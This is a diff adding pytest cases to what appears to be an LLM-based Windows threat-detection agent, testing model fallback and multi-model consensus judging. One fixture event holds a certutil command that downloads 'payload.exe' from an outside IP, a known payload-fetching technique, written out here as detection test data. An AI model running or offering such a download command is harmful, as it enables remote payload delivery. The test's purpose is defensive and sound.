@@ -243,5 +243,63 @@ def test_all_four_react_as_detector_capabilities():
     assert run_crit.detection_verdict.verdict_type == "SIGMA_CRITICAL_CONFIRMED"
     assert run_crit.detection_verdict.is_anomaly is True
     assert run_crit.detection_verdict.final_score >= 90
+    assert "multi_model_consensus_judge" in run_crit.detection_verdict.active_react_patterns
+    assert len(run_crit.detection_verdict.consensus_votes) >= 2
+    assert run_crit.detection_verdict.consensus_agreement == 1.0
+
+
+def test_react_auto_fallback_chain_and_multi_model_consensus_judge():
+    event = WindowsEvent(
+        timestamp=datetime.now(timezone.utc),
+        event_id=4688,
+        provider="Microsoft-Windows-Security-Auditing",
+        host="DESKTOP-3K305I1",
+        fields={
+            "SubjectUserName": "user_vanphong",
+            "NewProcessName": "C:\\Windows\\System32\\certutil.exe",
+            "CommandLine": "certutil.exe -urlcache -split -f http://198.51.100.7/payload.exe",
+        },
+    )
+
+    # Primary LLM fails (e.g. model not pulled or malformed output), secondary fallback model succeeds
+    def _failing_primary_llm(_msgs):
+        raise RuntimeError("Primary model connection timeout")
+
+    fallback_replies = iter(
+        [
+            '{"thought": "Fallback model inspecting process tree.", "action": "process_monitor", "action_input": {"host": "DESKTOP-3K305I1"}}',
+            '{"thought": "Fallback model concluding.", "action": "FINAL_ANSWER", "action_input": {}, "final_answer": "Fallback model confirmed LOLBin execution."}',
+        ]
+    )
+
+    # Multi-model consensus judge votes using the 3 installed local models (qwen2.5:7b-instruct + deepseek-r1:7b + qwen2.5-coder:3b-instruct)
+    judge_vote_callbacks = {
+        "qwen2.5:7b-instruct": lambda _ev: '{"score": 88, "is_anomaly": true, "rationale": "Primary judge detects certutil LOLBin"}',
+        "deepseek-r1:7b": lambda _ev: '<think>Analyzing grey-zone certutil execution in office hours...</think>{"score": 90, "is_anomaly": true, "rationale": "DeepSeek-R1 deep reasoning judge confirms anomalous LOLBin download"}',
+        "qwen2.5-coder:3b-instruct": lambda _ev: '{"score": 89, "is_anomaly": true, "rationale": "Coder judge flags -urlcache -split download command"}',
+    }
+
+    run = AgentRuntime().run_react_loop(
+        "Investigate grey-zone certutil execution with multi-model consensus and fallback",
+        events=(event,),
+        llm_step_fn=_failing_primary_llm,
+        fallback_llm_step_fns=[("deepseek-r1:7b", lambda _m: next(fallback_replies))],
+        judge_models=("qwen2.5:7b-instruct", "deepseek-r1:7b", "qwen2.5-coder:3b-instruct"),
+        judge_vote_fns=judge_vote_callbacks,
+        max_steps=4,
+        risk_score=45,
+    )
+
+    assert run.detection_verdict is not None
+    assert run.detection_verdict.fallback_used is True
+    assert run.detection_verdict.is_anomaly is True
+    assert run.detection_verdict.final_score >= 85
+    assert run.detection_verdict.judge_models == (
+        "qwen2.5:7b-instruct",
+        "deepseek-r1:7b",
+        "qwen2.5-coder:3b-instruct",
+    )
+    assert len(run.detection_verdict.consensus_votes) == 3
+    assert run.detection_verdict.consensus_agreement == 1.0
 
 
